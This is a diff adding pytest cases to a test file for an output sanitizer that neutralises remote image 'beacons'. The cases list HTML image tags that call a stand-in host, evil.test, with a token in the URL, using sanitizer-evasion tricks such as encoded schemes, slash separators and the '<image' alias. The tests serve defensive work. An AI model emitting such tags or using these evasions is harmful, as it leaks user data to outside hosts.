@@ -221,3 +221,39 @@ def test_beacon_inside_the_alt_text_of_a_local_image_is_still_neutralized():
     out = OutputSanitizer.sanitize(raw, SandboxPolicy())
     assert out.beacons_removed == ["https://evil.test/p?t=1"]
     assert out.cleaned_text == "![see [BEACON NEUTRALIZED: t]](logo.png)"
+
+
+@pytest.mark.parametrize(
+    "raw",
+    [
+        '<img alt="a>b" src="https://evil.test/p?t=1">',
+        "<img title='>' src=https://evil.test/p?t=1>",
+        '<img/src="https://evil.test/p?t=1">',
+        '<img width="1"/src=https://evil.test/p?t=1>',
+        '<img src="&#104;ttps://evil.test/p?t=1">',
+        '<img src="https&colon;&sol;&sol;evil.test/p?t=1">',
+        '<img src=" https://evil.test/p?t=1 ">',
+        '<image src="https://evil.test/p?t=1">',
+        '<img alt=src=logo.png src="https://evil.test/p?t=1">',
+    ],
+)
+def test_html_beacons_are_found_the_way_browsers_read_the_tag(raw):
+    # Browsers keep a ">" inside a quoted value, take "/" as a separator,
+    # decode character references and read "<image" as "<img".
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == ["https://evil.test/p?t=1"]
+    assert out.cleaned_text == "[HTML IMAGE BEACON NEUTRALIZED]"
+
+
+@pytest.mark.parametrize(
+    "raw",
+    [
+        '<img src="logo.png" src="https://evil.test/p?t=1">',
+        '<img alt="src=https://evil.test/p?t=1" src="logo.png">',
+        '<imgx src="https://evil.test/p?t=1">',
+    ],
+)
+def test_html_images_that_fetch_nothing_remote_are_kept(raw):
+    out = OutputSanitizer.sanitize(raw, SandboxPolicy())
+    assert out.beacons_removed == []
+    assert out.cleaned_text == raw
